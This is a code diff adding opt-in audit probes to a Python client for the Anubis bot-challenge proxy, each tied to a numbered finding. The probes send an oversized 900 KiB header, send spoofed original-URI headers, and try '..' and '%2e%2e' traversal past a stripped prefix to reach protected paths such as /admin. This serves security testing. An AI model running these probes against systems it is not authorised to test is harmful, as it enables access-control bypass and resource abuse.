@@ -3052,6 +3052,261 @@ class AnubisClient:
             details={"spoof_ip": spoof_ip},
         )
 
+    def probe_metadata_amplification(
+        self,
+        path: str = "/",
+        *,
+        size: int = 900 * 1024,
+        header: str = "User-Agent",
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: test whether a huge header is copied into challenge metadata.
+
+        Anubis v1.29.1 stores the full User-Agent, X-Real-IP and Referer in
+        the challenge record and in the challenge page JSON (Finding 3-1).
+        This sends one oversized header and reports how much of it comes back
+        in the embedded ``challenge.metadata`` object.
+        """
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        size = int(size)
+        if size < 1:
+            raise ValueError("size must be positive")
+        prefix = "Mozilla/5.0 " if header.lower() == "user-agent" else ""
+        if size > len(prefix):
+            value = prefix + "A" * (size - len(prefix))
+        else:
+            value = "A" * size
+        url = self._abs(path)
+        pairs: list[tuple[str, str]] = [(header, value)]
+        if self.x_real_ip is not None:
+            pairs.append(("X-Real-IP", str(self.x_real_ip)))
+        cookie = "; ".join(f"{c.name}={c.value}" for c in self.session.cookies)
+        if cookie:
+            pairs.append(("Cookie", cookie))
+        for k, v in (headers or {}).items():
+            pairs.append((str(k), str(v)))
+        try:
+            status, resp_headers, body = raw_http_request(
+                url, pairs, timeout=self.timeout
+            )
+        except (OSError, ValueError, http.client.HTTPException) as exc:
+            return ProbeResult(
+                name="metadata_amplification",
+                url=url,
+                details={
+                    "header": header,
+                    "requested_bytes": size,
+                    "accepted_large_header": False,
+                    "challenge_issued": False,
+                    "metadata_keys": [],
+                    "metadata_bytes": 0,
+                    "reflected_bytes": 0,
+                    "challenge_page_bytes": 0,
+                    "amplified": False,
+                },
+                body=f"request failed: {exc}",
+            )
+        ctype = ""
+        for k, v in resp_headers:
+            if k.lower() == "content-type":
+                ctype = v
+                break
+        challenged = self._is_challenge_parts(status, ctype, body)
+        challenge = parse_challenge(body) if challenged else None
+        metadata: dict = {}
+        if challenge is not None and isinstance(challenge.raw, dict):
+            chall_obj = challenge.raw.get("challenge")
+            if isinstance(chall_obj, dict) and isinstance(
+                chall_obj.get("metadata"), dict
+            ):
+                metadata = chall_obj["metadata"]
+        metadata_bytes = (
+            len(json.dumps(metadata, separators=(",", ":"))) if metadata else 0
+        )
+        reflected_bytes = max(
+            (
+                len(v)
+                for v in metadata.values()
+                if isinstance(v, str)
+            ),
+            default=0,
+        )
+        accepted = status not in (400, 413, 414, 431)
+        amplified = (
+            challenged
+            and reflected_bytes >= max(1024, size // 2)
+        )
+        return ProbeResult(
+            name="metadata_amplification",
+            url=url,
+            status=status,
+            challenged=challenged,
+            allowed=status < 400 and not challenged,
+            headers={k: v for k, v in resp_headers},
+            body=body[:2000],
+            details={
+                "header": header,
+                "requested_bytes": size,
+                "accepted_large_header": accepted,
+                "challenge_issued": challenged,
+                "metadata_keys": sorted(metadata),
+                "metadata_bytes": metadata_bytes,
+                "reflected_bytes": reflected_bytes,
+                "challenge_page_bytes": len(body),
+                "amplified": amplified,
+            },
+        )
+
+    def probe_subrequest_path_fallback(
+        self,
+        protected_uri: str = "/admin/secret",
+        *,
+        send_uri_header: bool = True,
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: test subrequest-mode path matching against the check endpoint.
+
+        Finding 2-1: in subrequest mode ``PathChecker`` falls back to the
+        fixed auth-check path, and the documented Nginx config does not send
+        the original URI at all. When ``send_uri_header`` is true the protected
+        URI is sent as both ``X-Original-Uri`` and ``X-Forwarded-Uri``; when
+        false no URI header is sent, matching the documented deployment.
+        """
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        url = self._abs(self.check_path)
+        send_headers = dict(headers or {})
+        if send_uri_header:
+            send_headers["X-Original-Uri"] = protected_uri
+            send_headers["X-Forwarded-Uri"] = protected_uri
+        try:
+            resp = self.session.get(
+                url,
+                headers=send_headers,
+                timeout=self.timeout,
+                allow_redirects=False,
+            )
+        except REQUEST_ERRORS as exc:
+            return ProbeResult(
+                name="subrequest_path_fallback",
+                url=url,
+                details={
+                    "protected_uri": protected_uri,
+                    "uri_header_sent": send_uri_header,
+                },
+                body=f"request failed: {exc}",
+            )
+        challenged = self._is_challenge(resp, resp.text)
+        allowed = resp.status_code < 400 and not challenged
+        parsed = urlsplit(url)
+        return ProbeResult(
+            name="subrequest_path_fallback",
+            url=url,
+            status=resp.status_code,
+            challenged=challenged,
+            allowed=allowed,
+            headers=dict(resp.headers),
+            body=resp.text[:2000],
+            details={
+                "protected_uri": protected_uri,
+                "uri_header_sent": send_uri_header,
+                "check_request_path": parsed.path,
+                "check_request_query": parsed.query,
+                "path_fallback_suspected": allowed,
+            },
+        )
+
+    def probe_strip_base_prefix(
+        self,
+        base_prefix: str = "/app",
+        protected_path: str = "/admin",
+        *,
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: test --strip-base-prefix against a sibling path (Finding 2-2).
+
+        Requests ``<prefix>../<protected_path>`` and its percent-encoded
+        ``%2e%2e`` spelling. A gate that strips on a bare string prefix
+        forwards ``../<protected_path>`` upstream while its policy saw the
+        unfixed path.
+        """
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        if not base_prefix.startswith("/"):
+            base_prefix = "/" + base_prefix
+        if not protected_path.startswith("/"):
+            protected_path = "/" + protected_path
+        candidates = [
+            f"{base_prefix}..{protected_path}",
+            f"{base_prefix}%2e%2e{protected_path}",
+        ]
+        variants: list[dict] = []
+        chosen: tuple[str, Any, str] | None = None
+        chosen_allowed = False
+        for candidate in candidates:
+            url = self._abs(candidate)
+            try:
+                resp = self.session.get(
+                    url,
+                    headers=dict(headers or {}),
+                    timeout=self.timeout,
+                    allow_redirects=False,
+                )
+            except REQUEST_ERRORS as exc:
+                variants.append(
+                    {"path": candidate, "error": str(exc), "allowed": False}
+                )
+                continue
+            challenged = self._is_challenge(resp, resp.text)
+            allowed = resp.status_code < 400 and not challenged
+            variants.append(
+                {
+                    "path": candidate,
+                    "status": resp.status_code,
+                    "challenged": challenged,
+                    "allowed": allowed,
+                    "location": resp.headers.get("Location", ""),
+                }
+            )
+            if chosen is None or (allowed and not chosen_allowed):
+                chosen = (candidate, resp, resp.text)
+                chosen_allowed = allowed
+        if chosen is None:
+            first_url = self._abs(candidates[0])
+            return ProbeResult(
+                name="strip_base_prefix",
+                url=first_url,
+                details={
+                    "base_prefix": base_prefix,
+                    "protected_path": protected_path,
+                    "variants": variants,
+                },
+                body="request failed",
+            )
+        candidate, resp, text = chosen
+        bypass = any(bool(v.get("allowed")) for v in variants)
+        challenged = self._is_challenge(resp, text)
+        return ProbeResult(
+            name="strip_base_prefix",
+            url=self._abs(candidate),
+            status=resp.status_code,
+            challenged=challenged,
+            allowed=resp.status_code < 400 and not challenged,
+            headers=dict(resp.headers),
+            body=text[:2000],
+            details={
+                "base_prefix": base_prefix,
+                "protected_path": protected_path,
+                "probe_path": candidate,
+                "variants": variants,
+                "bypass": bypass,
+            },
+        )
+
     # -- public API -------------------------------------------------------
     def get(self, path: str = "/", **kwargs: Any) -> requests.Response:
         """GET a URL, solving any anubis challenge on the way."""
@@ -3970,6 +4225,39 @@ def _main(argv: list[str]) -> int:
         help="opt-in: fetch URL with a spoofed X-Real-IP and report the decision (Finding C)",
     )
     parser.add_argument(
+        "--probe-metadata-amp",
+        action="store_true",
+        help=(
+            "opt-in: send a 900 KiB User-Agent and report how much is copied "
+            "into the challenge metadata (Finding 3-1)"
+        ),
+    )
+    parser.add_argument(
+        "--subrequest-fallback",
+        action="store_true",
+        help=(
+            "opt-in: subrequest-mode probe; URL is the protected path and is "
+            "sent as both URI headers to the check endpoint (Finding 2-1)"
+        ),
+    )
+    parser.add_argument(
+        "--subrequest-missing-uri",
+        action="store_true",
+        help=(
+            "opt-in: request the check endpoint with no original-URI header "
+            "(Finding 2-1 documented-Nginx shape)"
+        ),
+    )
+    parser.add_argument(
+        "--probe-strip-base-prefix",
+        metavar="PREFIX",
+        default=None,
+        help=(
+            "opt-in: test PREFIX../<URL path> against --strip-base-prefix "
+            "(Finding 2-2)"
+        ),
+    )
+    parser.add_argument(
         "--allow-remote-probes",
         action="store_true",
         help="allow opt-in probes against non-loopback targets",
@@ -4079,6 +4367,10 @@ def _main(argv: list[str]) -> int:
             args.dup_ua is not None,
             args.probe_og is not None,
             args.probe_x_real_ip is not None,
+            args.probe_metadata_amp,
+            args.subrequest_fallback,
+            args.subrequest_missing_uri,
+            args.probe_strip_base_prefix is not None,
         ]
     )
     parsed_url = urlsplit(args.url)
@@ -4133,6 +4425,18 @@ def _main(argv: list[str]) -> int:
                 report = client.probe_og_prefetch(
                     target_path,
                     forwarded_host=args.probe_og or None,
+                )
+            elif args.probe_metadata_amp:
+                report = client.probe_metadata_amplification(target_path)
+            elif args.subrequest_fallback:
+                report = client.probe_subrequest_path_fallback(target_path)
+            elif args.subrequest_missing_uri:
+                report = client.probe_subrequest_path_fallback(
+                    target_path, send_uri_header=False
+                )
+            elif args.probe_strip_base_prefix is not None:
+                report = client.probe_strip_base_prefix(
+                    args.probe_strip_base_prefix, target_path
                 )
             else:
                 report = client.probe_x_real_ip(
